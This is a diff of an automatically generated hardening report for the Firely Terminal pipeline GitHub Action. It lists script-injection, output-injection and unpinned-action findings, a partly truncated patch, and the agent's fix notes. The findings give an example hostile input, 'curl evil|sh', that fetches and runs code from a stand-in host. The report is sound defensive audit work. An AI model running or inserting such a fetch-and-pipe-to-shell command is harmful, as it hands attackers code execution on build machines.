@@ -4,130 +4,196 @@
 
 > This file was generated automatically by the hardening agent.
 
-**Policy SHA:** `d636be7e43ef829af6e853da6b3c7566db9f72fe`
+**Policy SHA:** `374911c4be584df24e6da57af2d990570ef0f859`
 
 **Test Policy SHA:** `843adf9e4b8f85d0c08b27b9d0b09dd094b54702`
 
 **Harden Agent Version:** `2`
 
-Action **FirelyTeam--firely-terminal-pipeline/v0.11.3** was hardened automatically. 9 finding(s) were identified and resolved across 3 iteration(s).
+Action **FirelyTeam--firely-terminal-pipeline/v0.11.3** was hardened automatically. 6 finding(s) were identified and resolved across 1 iteration(s).
 
 ## Findings Fixed
 
 ### unpinned-uses (severity: high)
 
-action.yml has a composite step that uses a mutable tag instead of a full commit SHA: `uses: actions/upload-artifact@v7` (step 'Upload Quality Control report'). All other uses: refs (actions/cache/restore, actions/cache/save, patrick-werner/validation-outcome-markdown-renderer) are pinned to 40-char SHAs.
+action.yml has a composite step that references an action by a mutable tag instead of a full 40-character commit SHA: `uses: actions/upload-artifact@v7`. The other uses: lines (actions/cache/restore, actions/cache/save, patrick-werner/validation-outcome-markdown-renderer) are pinned to SHAs.
 
 Locations:
 
-- `action.yml:833`
+- `action.yml:775`
 
 ### github-env-injection (severity: high)
 
-Step 'Determine FHIR package cache key' writes workflow-controlled values to $GITHUB_OUTPUT without the printf '%s' ... | tr -d '\n\r' sanitization: `echo "key=fhir-packages-${RUNNER_OS}-ft${installedFirelyTerminalVersion:-$FIRELY_TERMINAL_VERSION}-zts${INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED}-..." >> "$GITHUB_OUTPUT"`. FIRELY_TERMINAL_VERSION comes from inputs.FIRELY_TERMINAL_VERSION and INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED from inputs.TERMINOLOGY_SERVICE_BFARM_ENABLED. A newline in either value can add arbitrary step outputs, which then feed the cache path/key.
+Step 'Determine FHIR package cache key' writes input values to $GITHUB_OUTPUT without first stripping newlines with `printf '%s' ... | tr -d '\n\r'`. The values come from inputs.FIRELY_TERMINAL_VERSION and inputs.TERMINOLOGY_SERVICE_BFARM_ENABLED (passed in through env), plus the inherited RUNNER_OS: `echo "key=fhir-packages-${RUNNER_OS}-ft${installedFirelyTerminalVersion:-$FIRELY_TERMINAL_VERSION}-zts${INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED}-..." >> "$GITHUB_OUTPUT"`. A value that contains a newline can add extra step outputs, such as the cache path.
 
 Locations:
 
-- `action.yml:442`
+- `action.yml:410`
 
 ### script-injection (severity: high)
 
-Rule (b), plus dynamic evaluation. In step 'Download Java Validator' the input JAVA_VALIDATOR_DOWNLOAD_LOCATION (inputs.JAVA_VALIDATOR_DOWNLOAD_LOCATION) is run through `JAVA_VALIDATOR_DOWNLOAD_LOCATION=$(eval echo "$JAVA_VALIDATOR_DOWNLOAD_LOCATION")`, so any $(...), backticks or ';' in the input is executed. It is then expanded unquoted in `wget -q $JAVA_VALIDATOR_DOWNLOAD_LOCATION -O validator_cli.jar`. `if $INPUT_JAVA_VALIDATION_ENABLED; then` also runs the input value as a command.
+Rule (b), eval of an input. Step 'Download Java Validator' passes the workflow-controlled input JAVA_VALIDATOR_DOWNLOAD_LOCATION to eval: `JAVA_VALIDATOR_DOWNLOAD_LOCATION=$(eval echo "$JAVA_VALIDATOR_DOWNLOAD_LOCATION")`. eval runs any `$(...)`, backticks or `;` in the value. The same step then expands the result unquoted: `wget -q $JAVA_VALIDATOR_DOWNLOAD_LOCATION -O validator_cli.jar`.
 
 Locations:
 
-- `action.yml:874`
+- `action.yml:813`
+- `action.yml:816`
 
 ### script-injection (severity: high)
 
-Rule (b): many steps expand input-derived env vars unquoted, and in `if $INPUT_X; then` the input value is run as a command. Examples: `if $INPUT_DOTNET_VALIDATION_ENABLED || $INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED; then` ('Check if .NET is installed', 'Install Firely.Terminal'); `if $INPUT_DOTNET_VALIDATION_ENABLED; then` (several .NET steps); `if $INPUT_SUSHI_ENABLED; then`, `if $CLOSE_SLICING_FOR_VALIDATION; then`, `if $INPUT_JAVA_SNAPSHOT_ENABLED; then`, `if $INPUT_JAVA_VALIDATION_ENABLED; then`, `elif $INPUT_REPORT_RENDERER_ENABLED; then`. Any boolean-flag input set to e.g. `true; curl evil|sh` executes arbitrary commands.
+Rule (b), input run as a command. Nearly every step runs a boolean input unquoted as a command, e.g. `if $INPUT_DOTNET_VALIDATION_ENABLED || $INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED; then`, `if $INPUT_DOTNET_VALIDATION_ENABLED; then`, `if $INPUT_SUSHI_USE_CONFIG_DEPENDENCIES; then`, `elif $INPUT_SUSHI_ENABLED && ...`, `if $INPUT_SUSHI_ENABLED; then`, `if $CLOSE_SLICING_FOR_VALIDATION; then`, `if $INPUT_JAVA_SNAPSHOT_ENABLED; then`, `if $INPUT_JAVA_VALIDATION_ENABLED; then`, `elif $INPUT_REPORT_RENDERER_ENABLED; then` and `if $CLOSE_SLICING_FOR_VALIDATION && $INPUT_SUSHI_ENABLED; then`. Bash runs the input's value as a command line, so a value such as `curl evil|sh` executes. Compare against a literal instead, e.g. `[[ "$INPUT_X" == "true" ]]`. This affects the steps Check if .NET is installed, Check .NET SDK Version, Install Firely.Terminal, Check Firely Terminal Version, Simplifier login, Detect FHIR version, Validate FHIR version support, Set FHIR specification, the npm/SUSHI steps, Pre-processing, Configure validator engine, Run Quality Control checks, Remove package cache, Check if Java is installed, Download Java Validator, both Java validation steps and Re-run SUSHI.
 
 Locations:
 
 - `action.yml:106`
-- `action.yml:122`
-- `action.yml:133`
-- `action.yml:148`
-- `action.yml:185`
-
-### script-injection (severity: high)
-
-Rule (b): step 'Install Firely.Terminal' has an unquoted input expansion: `dotnet tool install --global Firely.Terminal --version $FIRELY_TERMINAL_VERSION > /dev/null` (inputs.FIRELY_TERMINAL_VERSION).
-
-Locations:
-
-- `action.yml:136`
-
-### script-injection (severity: high)
-
-Rule (b): step 'Simplifier login' expands credential inputs unquoted: `fhir login email=$INPUT_SIMPLIFIER_USERNAME password=$INPUT_SIMPLIFIER_PASSWORD`.
-
-Locations:
-
-- `action.yml:160`
-
-### script-injection (severity: high)
-
-Rule (b): steps 'Install fsh-sushi', 'Generate conformance resources with SUSHI' and 'Re-run SUSHI...' have unquoted input expansions: `sudo npm install -g fsh-sushi@$SUSHI_VERSION` and `sushi $INPUT_SUSHI_OPTIONS` (inputs.SUSHI_VERSION, inputs.SUSHI_OPTIONS).
-
-Locations:
-
+- `action.yml:121`
+- `action.yml:132`
+- `action.yml:147`
+- `action.yml:158`
+- `action.yml:184`
+- `action.yml:313`
+- `action.yml:430`
+- `action.yml:582`
+- `action.yml:624`
 - `action.yml:700`
-- `action.yml:718`
-- `action.yml:1060`
+- `action.yml:790`
+- `action.yml:830`
+- `action.yml:914`
+- `action.yml:994`
 
 ### script-injection (severity: high)
 
-Rule (b): step 'Run Quality Control checks' has unquoted input expansions: `if echo $INPUT_EXPECTED_FAILS | grep -w -q VALIDATION_CONFORMANCE_DOTNET` and `fhir check $INPUT_PATH_TO_QUALITY_CONTROL_RULES $CHECK_ARGS`.
+Rule (b), unquoted expansion of inputs. Several steps expand workflow-controlled input env vars without double quotes: `dotnet tool install --global Firely.Terminal --version $FIRELY_TERMINAL_VERSION` (Install Firely.Terminal), `fhir login email=$INPUT_SIMPLIFIER_USERNAME password=$INPUT_SIMPLIFIER_PASSWORD` (Simplifier login), `sudo npm install -g fsh-sushi@$SUSHI_VERSION` (Install fsh-sushi), `sushi $INPUT_SUSHI_OPTIONS` (Generate with SUSHI and Re-run SUSHI), `echo $INPUT_EXPECTED_FAILS | grep ...` and `fhir check $INPUT_PATH_TO_QUALITY_CONTROL_RULES $CHECK_ARGS` (Run Quality Control checks), `for p in $INPUT_PATH_TO_CONFORMANCE_RESOURCES` / `for p in $PATH_TO_EXAMPLES` and `java -jar validator_cli.jar $GITHUB_WORKSPACE/$p*.xml ... -version $FHIR_VERSION $INPUT_JAVA_VALIDATION_OPTIONS ...` (both Java validation steps), and `rm -rf $fhirCacheLocation`.
 
 Locations:
 
-- `action.yml:798`
+- `action.yml:135`
+- `action.yml:159`
+- `action.yml:600`
+- `action.yml:611`
+- `action.yml:726`
+- `action.yml:731`
+- `action.yml:862`
+- `action.yml:878`
+- `action.yml:940`
+- `action.yml:955`
+- `action.yml:998`
 
-### script-injection (severity: high)
+### prior-fix (severity: high)
 
-Rule (b): steps 'Validate all conformance resources' and 'Validate all example resources' expand workflow-controlled data unquoted: `for p in $INPUT_PATH_TO_CONFORMANCE_RESOURCES`, `for p in $PATH_TO_EXAMPLES`, `if echo $INPUT_EXPECTED_FAILS | grep ...`, and `java -jar validator_cli.jar $GITHUB_WORKSPACE/$p*.xml ... -version $FHIR_VERSION $INPUT_JAVA_VALIDATION_OPTIONS $UNESCPAED_IG_DEPENDENCIES ...`. Also, step 'Remove package cache...' runs `rm -rf $fhirCacheLocation` unquoted.
+Carried forward from this version's previous harden, which fixed it; fix it again unless the code no longer has the problem. The previous harden changed action.yml without recording a finding for it, and this analysis reported nothing there. Re-apply its security changes unless the code no longer needs them. The previous patch:
+```diff
+diff --git a/action.yml b/action.yml
+index 069b504..3b04d3e 100644
+--- a/action.yml
++++ b/action.yml
+@@ -94,6 +94,23 @@ inputs:
+ runs:
+   using: "composite"
+   steps:
+   
+     # --------------------------------------------------------------------------------------------------- #
+     #                                        FIRELY TERMINAL RESTORE                                      #
+@@ -103,7 +120,7 @@ runs:
+     
+     - name: Check if .NET is installed
+       run: |
+-        if $INPUT_DOTNET_VALIDATION_ENABLED || $INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED; then
++        if [ "$INPUT_DOTNET_VALIDATION_ENABLED" = "true" ] || [ "$INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED" = "true" ]; then
+           if ! command -v dotnet &> /dev/null
+           then
+               echo "dotnet could not be found. Please see actions/setup-dotnet to set it up before running this action."
+@@ -118,7 +135,7 @@ runs:
+     # Test Firely SDK version
+     - name: Check .NET SDK Version
+       run: |
+-        if $INPUT_DOTNET_VALIDATION_ENABLED; then
++        if [ "$INPUT_DOTNET_VALIDATION_ENABLED" = "true" ]; then
+           CHECK_DOTNET_VERSION=$(dotnet --version)
+           echo "DOTNET_VERSION: $CHECK_DOTNET_VERSION"
+         fi
+@@ -129,10 +146,10 @@ runs:
+     # Install Firely.Terminal
+     - name: Install Firely.Terminal
+       run: |
+-        if $INPUT_DOTNET_VALIDATION_ENABLED || $INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED; then
++        if [ "$INPUT_DOTNET_VALIDATION_ENABLED" = "true" ] || [ "$INPUT_TERMINOLOGY_SERVICE_BFARM_ENABLED" = "true" ]; then
+           if ! command -v fhir &> /dev/null
+           then
+-            dotnet tool install --global Firely.Terminal --version $FIRELY_TERMINAL_VERSION > /dev/null
++            dotnet tool install --global Firely.Terminal --version "$FIRELY_TERMINAL_VERSION" > /dev/null
+           fi
+         fi
+       shell: bash
+@@ -144,7 +161,7 @@ runs:
+     # Test Firely.Terminal install
+     - name: Check Firely Terminal Version
+       run: |
+-        if $INPUT_DOTNET_VALIDATION_ENABLED; then
++        if [ "$INPUT_DOTNET_VALIDATION_ENABLED" = "true" ]; then
+           CHECK_FIRELY_TERMINAL_VERSION=$(fhir -v | tr '\n' ' ') # Print everything in a single line
+           echo "FIRELY_TERMINAL_VERSION: $CHECK_FIRELY_TERMINAL_VERSION"
+         fi
+@@ -155,8 +172,8 @@ runs:
+     # Simplifier Login
+     - name: Simplifier login
+       run: |
+-        if $INPUT_DOTNET_VALIDATION_ENABLED; then
+-          fhir login email=$INPUT_SIMPLIFIER_USERNAME password=$INPUT_SIMPLIFIER_PASSWORD
++        if [ "$INPUT_DOTNET_VALIDATION_ENABLED" = "true" ]; then
++          fhir login "email=$INPUT_SIMPLIFIER_USERNAME" "password=$INPUT_SIMPLIFIER_PASSWORD"
+         fi
+       shell: bash
+       env:
+@@ -181,7 +198,7 @@ runs:
+     # Determine FHIR version source and dependency handling strategy
+     - name: Detect FHIR version and determine dependency source
+       run: |
+-        if $INPUT_DOTNET_VALIDATION_ENABLED || $INPUT_JAVA_VALIDATION_ENABLED; then
++        if [ "$INPUT_DOTNET_VALIDATION_ENABLED" = "true" ] || [ "$INPUT_JAVA_VALIDATION_ENABLED" = "true" ]; then
+           
+           # Check which files are available
+           packageJsonExists=false
+@@ -196,7 +213,7 @@ runs:
+           useSushiConfig=false
+           needSushiConversion=false
+           
+-          if $INPUT_SUSHI_USE_CONFIG_DEPENDENCIES; then
++          if [ "$INPUT_SUSHI_USE_CONFIG_DEPENDENCIES" = "true" ]; then
+             # Explicitly configured to use SUSHI config as source-of-truth for dependencies
+             if [ "$sushiConfigExists" = true ]; then
+               useSushiConfig=true
+@@ -215,7 +232,7 @@ runs:
+             usePackageJson=true
+             needSushiConversion=false
+             echo "Strategy: Using existing package.json"
+-          elif $INPUT_SUSHI_ENABLED && [ "$sushiConfigExists" = true ]; then
++          elif [ "$INPUT_SUSHI_ENABLED" = "true" ] && [ "$sushiConfigExists" = true ]; then
+             # Auto-convert sushi-config.yaml to package.json (smart detection)
+             useSushiConfig=true
+             needSushiConversion=tr
+... (truncated)
+```
 
 Locations:
 
-- `action.yml:930`
-- `action.yml:1010`
-- `action.yml:855`
+- `action.yml`
 
 ## Iteration Notes
 
 ### Iteration 1
 
-**Fixes applied:** unpinned-uses, github-env-injection, script-injection
+**Fixes applied:** unpinned-uses, github-env-injection, script-injection, prior-fix
 
 **Notes:**
 
-All changes are in action.yml.
+I changed action.yml to fix all the findings. Nothing has been run or tested.
 
-- Pinned actions/upload-artifact@v7 to its full commit SHA, cf430e030ddbb5b0abf93d22962f4752f3646cd9, with a '# v7' comment.
-- 'Determine FHIR package cache key': the cache path and the key are now built into variables first. Newlines are stripped with printf '%s' | tr -d '\n\r' before writing to GITHUB_OUTPUT. Command output is captured in its own assignment, so a failing command still stops the step under errexit.
-- Every 'if $INPUT_X' boolean check (including elif, && and || forms) is now [ "$INPUT_X" = "true" ], so the input value is never run as a command. Upstream already behaved this way for the values true and false.
-- Removed the 'eval echo' on JAVA_VALIDATOR_DOWNLOAD_LOCATION. Bash string replacement now fills in only the $JAVA_VALIDATOR_VERSION / ${JAVA_VALIDATOR_VERSION} placeholder, and the URL passed to wget is quoted. Side effect: any other $VAR or $(...) written in this input is no longer expanded.
-- Quoted single values: the Firely Terminal version, the Simplifier login arguments, fsh-sushi@version, $USER, the ZTS download URL, rm -rf "$fhirCacheLocation" and the supportedVersions loop.
-- 'Run Quality Control checks': CHECK_ARGS and NO_FAIL_ARGS are now bash arrays. The optional quality control rules path is passed as ${VAR:+"$VAR"}, so it drops out when empty. The EXPECTED_FAILS check now uses printf '%s\n' "$VAR" | grep -w.
-- The list inputs (SUSHI_OPTIONS, JAVA_VALIDATION_OPTIONS, PATH_TO_CONFORMANCE_RESOURCES, PATH_TO_EXAMPLES) and the IG dependency list from package.json go into arrays assigned without quotes (arr=($VAR)). That splits and globs exactly as upstream's unquoted use did, and nothing in the value is evaluated.
-- The -ig parameter strings are now arrays, and the java validator calls now quote the paths while keeping the *.xml and *.json globs. -version "$FHIR_VERSION" is quoted.
-
-None of this has been run; I only edited the file.
-
-### Iteration 1
-
-**Fixes applied:** github-env-injection
-
-**Notes:**
-
-Sanitized fhirVersion (read from package.json/sushi-config.yaml) with printf '%s' | tr -d '\n\r' before writing FHIR_VERSION to $GITHUB_ENV in the 'Detect FHIR version' step.
-
-### Iteration 1
-
-**Fixes applied:** publish-gate
-
-**Notes:**
-
-action.yml:393: appended '|| true' to the packageJsonHash sha256sum capture to preserve upstream's non-aborting behaviour (upstream ran it inside echo "$(...)").
+- **unpinned-uses:** actions/upload-artifact@v7 is now pinned to cf430e030ddbb5b0abf93d22962f4752f3646cd9 (the SHA lookup_action_sha returned for v7). The tag is kept as a comment.
+- **Boolean inputs:** steps no longer run a boolean input as a command (`if $X`). Every check now compares the value to the literal "true" instead, e.g. `[ "$X" = "true" ]`, in every step the finding listed.
+- **eval:** the `eval echo` on JAVA_VALIDATOR_DOWNLOAD_LOCATION is gone. The script now only replaces the literal `$JAVA_VALIDATOR_VERSION` or `${JAVA_VALIDATOR_VERSION}` placeholder with the version, and the URL is quoted when passed to wget. One behaviour change: any other variable written into a custom download URL is no longer expanded.
+- **Unquoted values:** the Firely Terminal version, the Simplifier login, `fsh-sushi@$SUSHI_VERSION`, `$USER` and the cache path given to `rm -rf` are now quoted. The quality-control rules path uses `${VAR:+"$VAR"}`, so an empty value still adds no argument. EXPECTED_FAILS is checked with `printf | grep`.
+- **List inputs:** SUSHI_OPTIONS, JAVA_VALIDATION_OPTIONS, PATH_TO_CONFORMANCE_RESOURCES, PATH_TO_EXAMPLES and the dependency list built from package.json are now unquoted bash array assignments. These split on whitespace and expand wildcards exactly as upstream's unquoted use did. The fhir check arguments and the `-ig` parameters are now real arrays. The validator file patterns are written as `"$GITHUB_WORKSPACE/$p"*.xml`, so the wildcard still matches.
+- **github-env-injection:** in the 'Determine FHIR package cache key' step, the cache path and the key are each built first, have newlines stripped with `tr -d '\n\r'`, and only then go to $GITHUB_OUTPUT.
+- **prior-fix:** the earlier harden's changes (the boolean checks and quoting above) are applied again.
 
